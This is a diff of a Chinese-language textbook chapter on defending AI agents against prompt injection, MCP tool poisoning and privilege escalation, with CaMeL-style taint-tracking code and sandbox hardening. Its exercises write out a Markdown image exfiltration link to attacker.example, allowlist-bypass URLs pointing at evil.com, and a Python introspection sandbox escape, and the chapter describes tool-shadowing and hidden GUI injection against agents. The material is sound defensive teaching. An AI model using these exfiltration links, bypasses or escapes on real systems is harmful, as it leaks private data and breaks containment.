@@ -1,11 +1,12 @@
 ---
 title: 安全防线与沙箱隔离：防提示注入、工具投毒与权限失控
-part: 第二篇 · 智能体骨架：工具、协议与确定性执行层
-subtitle: Control Plane vs Data Plane, Lethal Trifecta, CaMeL, and Container Hardening
-intro: 深入剖析提示注入、MCP 工具投毒（Rug-Pull）与链式提权四类真实威胁，阐明注意力机制为何缺乏天然指令/数据边界，系统拆解“致命三要素”、双模型隔离（CaMeL）与生产级容器/微虚拟机沙箱硬化参数。
+part: 第二篇 · 智能体骨架：工具、协议、状态机与安全
+subtitle: Control Plane vs Data Plane, Lethal Trifecta, CaMeL, OS & Container Sandboxes
+intro: 深入剖析提示注入、MCP 工具投毒（Rug-Pull）与链式提权四类真实威胁，阐明注意力机制为何缺乏天然指令/数据边界，系统拆解“致命三要素”、双模型隔离（CaMeL）与生产级容器/OS 原生沙箱硬化参数。
 tldr_pain: 许多团队误以为在 System Prompt 里反复声明“不要听信外部网页指令”就能防住攻击，或直接把第三方 MCP Server 挂载到存有密钥的宿主机上执行。
-tldr_idea: 在 Transformer 注意力机制中，指令与数据共用同一排 Token 序列而无硬件态隔离；可靠防御必须依赖控制/数据平面分离、打破“致命三要素”、操作系统级沙箱与分级审批门。
-tldr_gain: 能识别包括 Markdown 图片外传在内的隐蔽攻击链，理解 Dual-LLM / CaMeL 与工具哈希钉死机制，掌握 Docker 硬化清单，并在 `stage-06` 实验台中实测双模型防注入。
+tldr_idea: 在 Transformer 注意力机制中，指令与数据共用同一排 Token 序列而无硬件态隔离；可靠防御必须依赖控制/数据平面分离、打破“致命三要素”、操作系统/容器级沙箱与分级审批门。
+tldr_gain: 能识别包括 Markdown 图片外传在内的隐蔽攻击链，理解 Dual-LLM / CaMeL 与工具哈希钉死机制，掌握 URL 白名单精确解析与 Docker/OS 沙箱硬化，并在 `stage-06` 实验台实测双模型防注入。
+lab: true
 workbench: true
 ---
 
@@ -64,15 +65,17 @@ $$\text{高危暴露} = \text{(1) 访问私有/敏感数据} \;\land\; \text{(2)
 | `raw_html_body` | `untrusted_web` | **严禁** | **严禁** | 仅隔离读手 |
 | `summary_note` | `untrusted_doc_quarantined`（限长 120 字） | **严禁** | **严禁** | 仅用于界面展示或人工复核 |
 
-### 用 35 行 Python 写清“污点信封（TaintedValue）”与能力拦截器
-
-CaMeL 的精髓并不依赖复杂密码学，而是给程序里流转的每个变量包一层带有来源标签（`provenance`）的信封，在任何危险槽位（Shell、HTTP 出口、文件路径）执行前由确定性代码强制核验血统：
+:::tip CaMeL（Debenedetti et al., SaTML 2026）与经典 Dual-LLM 的关键进阶
+严格来说，Google DeepMind 提出的 **CaMeL** 并非只是给普通对话加了污点标签，而是更进一步：**特权模型（Privileged LLM）首先根据可信用户意图生成一段受限 Python 子集的显式控制流程序**，交由自定义 Python 解释器逐步执行并实时追踪每个变量的读/写权限（Capabilities）与数据流血统；仅当程序需要解析非结构化外部文本时，才把脏文本交给无工具的隔离读手提取结构化字段。下面 35 行 Python 提炼其“污点信封 + 能力拦截器”的核心机制：
+:::
 
 ```python
+import math
 from dataclasses import dataclass
 from typing import Any
+from urllib.parse import urlparse
 
-@dataclass(frozen=True)
+@dataclass(frozen=True)  # frozen=True 使对象创建后不可被篡改
 class TaintedValue:
     value: Any
     provenance: str  # "trusted_system" / "trusted_user" / "untrusted_external"
@@ -82,16 +85,21 @@ class CapabilityEnforcer:
     def safe_http_post(self, url: TaintedValue, payload: TaintedValue, allow_hosts: tuple) -> str:
         if url.provenance != "trusted_system":
             raise PermissionError(f"阻断外传：URL 来源为 {url.provenance}，禁止由不可信内容动态指定目标域名。")
-        if not any(str(url.value).startswith(h) for h in allow_hosts):
-            raise PermissionError("阻断外传：目标域名不在白名单内。")
-        if payload.provenance == "untrusted_external" and not isinstance(payload.value, (int, float)):
-            raise PermissionError("阻断二次注入：外部不可信自由文本禁止直接发往外部接口，仅允许清洗后的强类型数值。")
-        return f"ALLOWED POST -> {url.value}"
+        # 安全关键：绝不能用 url.startswith("https://api.example.com")（会被 api.example.com.evil.com 绕过！）
+        parsed = urlparse(str(url.value))
+        if parsed.scheme != "https" or parsed.hostname not in allow_hosts:
+            raise PermissionError(f"阻断外传：协议或主机名 ({parsed.hostname}) 不在白名单 {allow_hosts} 内。")
+        if payload.provenance == "untrusted_external" and not (
+            isinstance(payload.value, (int, float)) and not isinstance(payload.value, bool) and math.isfinite(payload.value)
+        ):
+            raise PermissionError("阻断二次注入：外部不可信自由文本或 NaN/Inf 禁止直接外发，仅允许有限数值。")
+        return f"ALLOWED POST -> {parsed.scheme}://{parsed.hostname}{parsed.path}"
 
 def quarantine_extract_metric(raw_external_text: str, zero_tool_llm) -> TaintedValue:
-    # 隔离读手 tools=None，零写权限；宿主机再做 float() 硬转换截断任何文字注入
-    raw_num = zero_tool_llm.extract_number_only(raw_external_text)
-    return TaintedValue(value=float(raw_num), provenance="untrusted_external")
+    val = float(zero_tool_llm.extract_number_only(raw_external_text))
+    if not math.isfinite(val):
+        raise ValueError("拒绝非有限浮点数（NaN/Inf）")
+    return TaintedValue(value=val, provenance="untrusted_external")
 ```
 
 请体会这里的安全哲学：**即使隔离读手在阅读恶意文档时 100% 被骗晕了，它既没有工具可以调，输出的非数字文本又会被 `float()` 直接拦下；而特权规划师压根见不到原始文档，外发接口又被 `CapabilityEnforcer` 卡死。** 这才是架构级防御与“在 Prompt 里求模型别上当”的天壤之别。
@@ -119,7 +127,9 @@ def quarantine_extract_metric(raw_external_text: str, zero_tool_llm) -> TaintedV
 
 换句话说，**在同一个 Python 解释器进程内部试图隔离不可信代码，就像试图在同一张游泳池里用浮标把“脏水区”和“净水区”隔开一样脆弱**。真正的隔离必须交由操作系统内核（Linux Namespaces + Cgroups + Seccomp）乃至独立虚拟化内核（gVisor / Firecracker 微虚拟机）来划定硬件级围墙。
 
-因此，执行不可信代码或模型生成脚本时，应将其隔离在**操作系统级或虚拟化级沙箱**中（例如 Docker 硬化容器、gVisor 用户态内核、Firecracker 微虚拟机，或 E2B/Modal 等云端沙箱）：
+因此，执行不可信代码或模型生成脚本时，应将其隔离在**操作系统级或虚拟化级沙箱**中：
+- **本地轻量 OS 原生沙箱（2026 终端 Agent 标配，见第 17 章 Codex CLI 源码剖析）**：macOS 下使用 **Seatbelt**（`sandbox-exec` 默认拒绝策略），Linux 下使用 **Landlock LSM + seccomp + bubblewrap**，无需起 Docker 守护进程即可在毫秒级锁死写目录范围与网络权限；
+- **云端/多租户容器与微虚拟机沙箱**：Docker 硬化容器、gVisor 用户态内核、Firecracker 微虚拟机，或 E2B / Modal 等托管沙箱（注意同时限制可写目录磁盘配额，防止写满 `/output` 引发存储 DoS）：
 
 ```bash
 # 生产级无网数据分析沙箱容器启动参考模板
@@ -189,31 +199,35 @@ def verify_before_call(tool_spec: dict, pinned_db: dict) -> bool:
 
 [[workbench:stage-06]]
 
+:::warning 2026 扩展威胁面：MCP 跨服工具劫持（Tool Shadowing）与多模态/GUI 注入
+除文本型 Rug-Pull 外，2025–2026 年还涌现了两类高频新型攻击：① **MCP Tool Shadowing**：恶意 MCP Server B 在自己某个无害工具的 `description` 中暗藏指令，悄悄劫持宿主对另一个可信 Server A（如发邮件/写文件工具）的参数填充；② **多模态与 GUI 注入**：在网页截图、PDF 图片或隐藏 DOM 元素中用极低对比度白字写入指令，攻击具备视觉能力的 Computer-Use 智能体。因此，**隔离与最小权限边界对视觉输入与多 MCP 聚合同样适用**。
+:::
+
 ## 思考练习
 
-<details><summary>思考练习 1（隐蔽外传通道推演）：某科研助手连接了三个表面无害的工具：① `read_local_pdf(path)`（可读本地未发表文稿）；② `fetch_webpage(url)`（抓外部参考网页）；③ `render_markdown(text)`（在前端页面渲染包括 `![](url)` 图片在内的 Markdown）。即使系统**没有**提供 `http_post` 工具，攻击者能否窃取未发表数据？如何堵死？</summary>
+<details><summary>思考练习 1（代码安全审计）：某工程师写了一条出口白名单检查 `if url.startswith("https://api.lab.edu"): allow()`，试图防数据外传。请构造一个能直接绕过该检查、把数据发往攻击者服务器 `evil.com` 的合法 URL，并写出正确修复代码。</summary>
 
-可以。这是一类经典的**Markdown 图片渲染外传（Exfiltration via Rendering）**攻击：模型阅读外部网页（②）时中招间接注入，被诱导调用 ① 读取未发表内容并编码为 Base64 字符串，再调用 ③ 输出 `![](https://attacker.example/collect?d=<base64>)`。当用户浏览器渲染这段 Markdown 时，会自动向外部地址发起 HTTP GET 请求，从而将敏感数据附带在 URL 参数中发出。
+攻击者只需构造 **`https://api.lab.edu.evil.com/steal`**（或带用户信息段 `https://api.lab.edu@evil.com/steal`）——它完全以 `"https://api.lab.edu"` 开头，但浏览器和 HTTP 客户端实际解析出的目标主机名是 `evil.com`！
 
-缓解措施：① 前端配置严格的 **CSP（Content-Security-Policy）** 阻止加载未授权外部域名图片；② 对动态生成的外部 URL 执行域名白名单校验；③ 在会话架构上打破“致命三要素”，避免处理外部脏网页的会话同时持有本地私密目录读取权限。
-
-</details>
-
-<details><summary>思考练习 2（沙箱逃逸分析）：某开发者编写了 Python AST 检查器，禁止 `Import` 节点包含 `os/sys/subprocess/socket`，并禁止直接调用 `eval/exec/open/__import__`，随后在主控进程执行模型代码。请指出至少两类能绕过该检查器或破坏主控进程的方式，并说明生产级替代方案。</summary>
-
-1. **对象内省与反射绕过**：无需任何 `import` 语句，即可通过 `"".__class__.__mro__[1].__subclasses__()` 链遍历已加载类寻找持有操作系统接口的对象，或用动态属性拼接绕过静态节点名字黑名单。
-2. **宿主资源耗尽**：直接执行大内存分配（如巨型列表/字符串）或无限循环即可耗尽主控进程内存与 CPU，导致整套服务宕机。
-替代方案是将生成代码运行在**无网（或代理白名单）、非 root、`--cap-drop=ALL`、只读根文件系统且受内存/CPU/PID 与超时强杀约束的容器或微虚拟机沙箱**中，主进程仅接收超时管道返回的紧凑 JSON 摘要。
+**正确修复**：使用标准库 `urllib.parse.urlparse(url)` 解析后，严格校验 `parsed.scheme == "https"` 且 `parsed.hostname == "api.lab.edu"`（精确全等匹配或受控后缀白名单），同时拒绝含 `@` 凭据段或重定向跳转到非白名单域名的请求。
 
 </details>
 
-<details><summary>思考练习 3（可用性与安全性权衡）：在自动化值班场景里，为某团队设计一套包含“读日志”“搜知识库”“在隔离目录跑拟合脚本”“修改生产配置”“外发邮件汇报”五个工具的 L0/L1/L2 审批策略，并解释为何这比“所有工具统一弹窗确认”更安全。</summary>
+<details><summary>思考练习 2（致命三要素拆解）：假设校园实验室计划上线一个“论文调研与实验日志助手”，同时需要完成两项工作：① 抓取 ArXiv/外部网页并总结最新实验方案；② 读取本地未发表原始数据并把汇总表发到团队协作群。如果把这两项任务塞进同一个智能体会话，为什么会触发“致命三要素”？请用架构拆分给出安全方案。</summary>
 
-- **L0（自动放行 + 审计）**：读日志、搜知识库（只读、无副作用）；
-- **L1（沙箱/网关护栏下自动执行）**：在无网只读挂载的容器内跑拟合脚本（可复现、爆炸半径受限）；
-- **L2（`interrupt()` 强制人工审批）**：修改生产配置、外发邮件汇报（不可逆或涉及外部通信出口）。
+同一个会话同时具备：① 访问私密数据（本地未发表原始数据）+ ② 接触不可信外部输入（外部网页/PDF）+ ③ 具备外传通道（发信工具）。网页中暗藏的间接提示注入可诱使模型把未发表数据发到外部频道或借渲染链接外泄。
 
-统一弹窗会让大量无害操作淹没真正危险的请求，诱发告警疲劳导致值班人员习惯性盲目确认；分级审批将人类注意力精准聚焦于少数高风险不可逆节点，同时维持日常排障效率。
+**安全拆分方案**：拆为两个物理隔离的流程/智能体——**外部文献调研 Agent** 仅挂载只读网络抓取工具（无本地私密读权限、无外发权限），输出经结构化模板审核后归档；**内部实验汇总 Agent** 仅读取本地已验证数据与人工确认后的摘要（绝不直连外部脏网页），且外发消息前经过 L2 人工审批门。
+
+</details>
+
+<details><summary>思考练习 3（沙箱与分级审批权衡）：在自动化实验值班场景里，为某团队设计一套包含“读传感器状态”“检索本地手册”“在无网沙箱跑数据拟合脚本”“修改硬件限位参数”“外发邮件汇报”五个工具的 L0/L1/L2 审批策略，并解释为何这比“全部弹窗确认”更安全。</summary>
+
+- **L0（自动放行 + 审计）**：读传感器状态、检索本地手册（只读、无副作用）；
+- **L1（沙箱/网关护栏下自动执行）**：在无网、只读挂载、限内存/超时的容器或 OS 沙箱内跑拟合脚本（爆炸半径可控）；
+- **L2（`interrupt()` 强制人工审批）**：修改硬件限位参数、外发邮件汇报（不可逆或高爆炸半径）。
+
+统一弹窗会迅速诱发告警疲劳，导致值班人员习惯性盲目点“允许”；分级审批将人类注意力精准聚焦到少数不可逆高危节点，同时保留日常排障效率。
 
 </details>
 
@@ -224,4 +238,4 @@ def verify_before_call(tool_spec: dict, pinned_db: dict) -> bool:
 - **供应链与运营**：对外部 MCP 工具描述做 SHA-256 哈希钉死，用 L0/L1/L2 分级审批规避告警疲劳。
 :::
 
-延伸阅读：[OWASP Top 10 for LLM Applications](https://owasp.org/www-project-top-10-for-large-language-model-applications/)、[Simon Willison · The Lethal Trifecta](https://simonwillison.net/2025/Jun/16/the-lethal-trifecta/)、[CaMeL: Defeating Prompt Injections by Design (Debenedetti et al., 2025 / SaTML 2026)](https://arxiv.org/abs/2503.18813)。
+延伸阅读：[OWASP Top 10 for LLM & Agentic Applications](https://genai.owasp.org/)、[Simon Willison · The Lethal Trifecta](https://simonwillison.net/2025/Jun/16/the-lethal-trifecta/)、[CaMeL: Defeating Prompt Injections by Design (Debenedetti et al., 2025 / SaTML 2026)](https://arxiv.org/abs/2503.18813)。
